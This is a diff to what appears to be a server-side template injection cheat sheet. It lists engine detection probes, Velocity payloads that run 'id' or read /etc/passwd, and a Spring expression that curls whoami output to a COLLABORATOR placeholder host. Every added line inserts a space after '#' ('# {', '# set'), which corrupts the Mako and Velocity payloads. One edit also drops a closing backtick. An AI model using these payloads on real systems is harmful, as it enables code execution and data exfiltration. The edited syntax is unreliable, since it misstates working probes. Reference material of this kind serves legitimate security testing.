@@ -89,7 +89,7 @@ HTTP headers (User-Agent, Referer) reflected in error pages
 {%              // Jinja2 / Twig / Smarty
 ${              // Freemarker / Velocity / Thymeleaf
 <%=             // ERB
-#{              // Mako
+# {              // Mako
 *{              // Thymeleaf
 render_template
 Template.render
@@ -157,7 +157,7 @@ smarty
 {{7*7}}          → 49 = Jinja2 / Twig / Smarty
 ${7*7}           → 49 = Freemarker / Velocity / Thymeleaf
 <%= 7*7 %>       → 49 = ERB
-#{7*7}           → 49 = Mako
+# {7*7}           → 49 = Mako
 *{7*7}           → 49 = Thymeleaf (Spring)
 {{7*'7'}}        → 7777777 = Jinja2 (string repeat); 49 = Twig (type coercion)
 ${7*'7'}         → 49 = Freemarker; error = Velocity
@@ -283,22 +283,22 @@ ${T(java.lang.Runtime).getRuntime().exec("curl http://COLLABORATOR/$(whoami)")}
 **Detection:**
 ```
 ${7*7}
-#set($x=7*7)${x}
+# set($x=7*7)${x}
 ```
 
 **RCE:**
 ```java
-#set($x=$class.inspect("java.lang.Runtime").getRuntime().exec("id"))
+# set($x=$class.inspect("java.lang.Runtime").getRuntime().exec("id"))
 
 # Alternative
-#set($str=$class.inspect("java.lang.String"))
-#set($rt=$class.inspect("java.lang.Runtime"))
+# set($str=$class.inspect("java.lang.String"))
+# set($rt=$class.inspect("java.lang.Runtime"))
 $rt.getRuntime().exec("id")
 ```
 
 **File read:**
 ```java
-#set($x=$class.inspect("java.io.FileReader").new("/etc/passwd"))
+# set($x=$class.inspect("java.io.FileReader").new("/etc/passwd"))
 ```
 
 ### ERB (Ruby / Rails)
@@ -329,7 +329,7 @@ $rt.getRuntime().exec("id")
 
 **Detection:**
 ```
-#{7*7}
+# {7*7}
 ${7*7}
 ```
 
@@ -376,7 +376,7 @@ ${T(org.springframework.util.StreamUtils).copyToByteArray(T(java.lang.Runtime).g
 
 ## Common Root Causes
 
-1. **User input concatenated into template strings** — The most common pattern. Developer builds a template string with `.format()` or string interpolation: `EmailTemplate(f"Dear {{name}}, your invoice {{invoice_id}}").render(user_input=...). If any user-supplied field is also wrapped in `{{...}}`, the engine evaluates it.
+1. **User input concatenated into template strings** — The most common pattern. Developer builds a template string with `.format()` or string interpolation: `EmailTemplate(f"Dear {{name}}, your invoice {{invoice_id}}").render(user_input=...). If any user-supplied field is also wrapped in `{{...}}, the engine evaluates it.
 
 2. **CMS preview/render features** — Content management systems let users preview pages, posts, or emails. The preview endpoint renders the user's content through the full template pipeline, evaluating any injected template expressions.
 
